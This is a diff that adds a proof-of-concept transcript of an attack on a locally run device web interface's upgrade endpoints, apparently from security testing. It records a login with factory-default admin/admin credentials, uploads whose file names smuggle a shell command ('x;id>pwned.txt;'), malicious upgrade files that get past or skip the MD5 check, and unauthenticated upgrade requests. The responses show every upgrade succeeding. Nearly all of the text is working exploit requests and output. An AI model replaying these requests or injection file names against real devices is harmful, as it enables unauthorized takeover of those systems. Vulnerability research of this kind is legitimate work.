@@ -1,0 +1,77 @@
+[host] curl -sS -i -X POST --data path=/usr/local/upgrades/bootpoc http://127.0.0.1:<port>/upgrade.do   (anonymous, raw response)
+HTTP/1.1 200 OK
+Content-Length: 0
+
+B04-17 PoC transcript  target=http://127.0.0.1:42061  started=2026-12-29T04:09:49
+factory-default credentials used: admin / admin (6000V.sql, table user_info)
+=== STEP 1: POST /upgrade.do ===
+>>> body: path=%2Fusr%2Flocal%2Fupgrades%2Fbootpoc
+<<< HTTP 200  (0.01 s, 0 body bytes)
+=== STEP 2: POST /login.do?loginType=0 ===
+>>> body: username=admin&password=admin
+<<< HTTP 302  (0.01 s, 0 body bytes)
+<<< Location: jsp/layout/main.jsp
+### login with admin/admin: SUCCESS
+=== STEP 3a: POST /uploadUpgradeFile.do?type=1 ===
+>>> multipart part name="upgardeFile" filename="x;id>pwned.txt;.upg"
+<<< HTTP 200  (0.08 s, 49 body bytes)
+<<< {"resultType":1,"resultMessage":"Upload_Success"}
+=== STEP 3b: POST /uploadUpgradeFile.do?type=1 ===
+>>> multipart part name="upgardeFile" filename="x;id>${HOME}pbi_pwned2.txt;.upg"
+<<< HTTP 200  (0.70 s, 49 body bytes)
+<<< {"resultType":1,"resultMessage":"Upload_Success"}
+=== STEP 4: POST /uploadUpgradeFile.do?type=1 ===
+>>> multipart part name="upgardeFile" filename="evil_nomd5.upg"
+<<< HTTP 200  (0.01 s, 49 body bytes)
+<<< {"resultType":1,"resultMessage":"Upload_Success"}
+=== STEP 5: POST /uploadUpgradeFile.do?type=1 ===
+>>> multipart part name="upgardeFile" filename="evil_md5.upg"
+<<< HTTP 200  (0.01 s, 49 body bytes)
+<<< {"resultType":1,"resultMessage":"Upload_Success"}
+=== STEP 6: POST /uploadUpgradeFile.do?type=1 ===
+>>> multipart part name="upgardeFile" filename="evil_badmd5.upg"
+<<< HTTP 200  (0.01 s, 99 body bytes)
+<<< {"resultType":0,"resultMessage":"MD5 checkout failure. There is a problem with the update file!!!"}
+=== STEP 7a: POST /upgrade.do ===
+>>> body: path=/usr/local/upgrades/evil_nomd5
+<<< HTTP 200  (0.02 s, 50 body bytes)
+<<< {"resultType":1,"resultMessage":"Upgrade_Success"}
+=== STEP 7b: POST /upgrade.do ===
+>>> body: path=/usr/local/upgrades/evil_md5
+<<< HTTP 200  (0.01 s, 50 body bytes)
+<<< {"resultType":1,"resultMessage":"Upgrade_Success"}
+=== STEP 7c: POST /upgrade.do ===
+>>> body: path=/usr/local/upgrades/evil_badmd5
+<<< HTTP 200  (0.00 s, 50 body bytes)
+<<< {"resultType":1,"resultMessage":"Upgrade_Success"}
+=== STEP 7d: POST /upgrade.do ===
+>>> body: path=/usr/local/upgrades/bootpoc
+<<< HTTP 200  (0.01 s, 50 body bytes)
+<<< {"resultType":1,"resultMessage":"Upgrade_Success"}
+<<< HTTP 200  (0.01 s, 1157 body bytes)
+=== STEP 8: GET /getSystemInfo.do ===
+[step 8 JSON shown one field per line; fields deviceSerialnumber, productName, liscenseStatus, lastModified, size,
+ timeZoneID, systemTime and baseEmpowerInfo omitted]
+<<< {"deviceName":"Unauthorized",
+<<< "deviceVersion":"1.1.1.1",
+<<< "upgradeInfos":[
+<<< {"name":"bootpoc",
+<<< "path":"/usr/local/upgrades/bootpoc",
+<<< "version":"7.7.7",
+<<< "md5":null},
+<<< {"name":"x;id\u003epwned.txt;",
+<<< "path":"/usr/local/upgrades/x;id\u003epwned.txt;",
+<<< "version":"9.9.9",
+<<< "md5":"69f50c739ff5fb4ea2eb22731e0822a7"},
+<<< {"name":"x;id\u003e${HOME}pbi_pwned2.txt;",
+<<< "path":"/usr/local/upgrades/x;id\u003e${HOME}pbi_pwned2.txt;",
+<<< "version":"9.9.8",
+<<< "md5":"69f50c739ff5fb4ea2eb22731e0822a7"},
+<<< {"name":"evil_nomd5",
+<<< "path":"/usr/local/upgrades/evil_nomd5",
+<<< "version":"9.9.10",
+<<< "md5":"eb0face8d116d96c08e732d4ea0eb74d"},
+<<< {"name":"evil_md5",
+<<< "path":"/usr/local/upgrades/evil_md5",
+<<< "version":"9.9.11",
+<<< "md5":"82e661ad44cb4998501c3000f25ab71e"}],
